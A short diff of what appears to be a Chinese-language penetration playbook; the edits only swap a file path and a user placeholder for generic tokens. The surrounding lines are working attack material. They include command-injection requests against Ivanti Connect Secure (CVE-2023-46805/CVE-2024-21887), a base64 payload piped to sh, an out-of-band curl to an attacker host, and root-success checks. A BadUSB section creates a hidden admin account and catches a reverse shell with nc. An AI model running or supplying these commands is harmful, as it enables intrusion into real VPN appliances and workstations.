@@ -113,14 +113,14 @@ curl -sk -X POST "https://[T]/api/v1/totp/user-backup-code/../../license/keys-st
 curl -sk -X POST "https://[T]/api/v1/totp/user-backup-code/../../license/keys-status/;echo%20Y21rZGlyPi90bXAvZDtjaG1vZCAreCAvdG1wL2Q7L3RtcC9k%20|base64%20-d|sh;" | head -c 200
 # 带外确认
 curl -sk -X POST "https://[T]/api/v1/totp/user-backup-code/../../license/keys-status/;curl%20[ATT]/p%3Fh%3D%24(hostname);" 
-curl -sk -X POST "https://[T]/api/v1/totp/user-backup-code/../../license/keys-status/;ls%20-la%20/home/runtime/tmp/tt/;" | head -c 600
+curl -sk -X POST "https://[T]/api/v1/totp/user-backup-code/../../license/keys-status/;ls%20-la%20<WORKDIR>/tmp/tt/;" | head -c 600
 ```
 
 **判据**
 
 - `system-information` 在无 cookie 时返回 200 + `<system-information>` XML → 46805 成立。
 - `keys-status/;id;` 返回体含 `uid=0(root) gid=0(root)` → 21887 成立。
-- `/home/runtime/tmp/tt/silverpearl.pm` 时间戳与其它 .pm 不一致 → 已被前人改过。
+- `<WORKDIR>/tmp/tt/silverpearl.pm` 时间戳与其它 .pm 不一致 → 已被前人改过。
 - 已修复基线：9.1R18.4 / 22.7R2.4 对 `../..` 返回 400 且 `keys-status` 拒绝分号。
 
 ### 1.3 Fortinet FortiGate — CVE-2022-42475 与 CVE-2018-13379
@@ -912,7 +912,7 @@ java -jar duckencoder.jar -i payload.txt -o inject.bin
 # Rubber Ducky 直接放 payload.dd；Digispark 用 Arduino IDE 烧 digikeyboard 示例
 ```
 
-**判据**：目标机 `net user svc-backup` 存在且属于 `Administrators`；`netstat -ano | findstr :3389` 有 LISTENING；`[ATT]` 侧 `nc -lvnp 4444` 收到 `PS C:\Users\[USER]>` 提示符。
+**判据**：目标机 `net user svc-backup` 存在且属于 `Administrators`；`netstat -ano | findstr :3389` 有 LISTENING；`[ATT]` 侧 `nc -lvnp 4444` 收到 `PS C:\Users\<USER>` 提示符。
 
 ### 5.22 RFID / NFC — mfoc 破解 Mifare Classic + Proxmark 克隆
 
